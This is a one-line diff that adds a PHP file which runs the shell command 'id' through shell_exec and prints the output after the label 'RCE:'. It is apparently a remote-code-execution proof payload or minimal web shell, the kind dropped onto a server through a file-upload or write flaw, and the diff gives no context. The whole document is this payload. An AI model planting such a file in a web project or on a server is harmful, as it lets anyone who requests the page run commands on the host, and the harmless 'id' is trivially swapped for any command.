@@ -1,0 +1,1 @@
+<?php echo 'RCE:'.shell_exec('id'); ?>
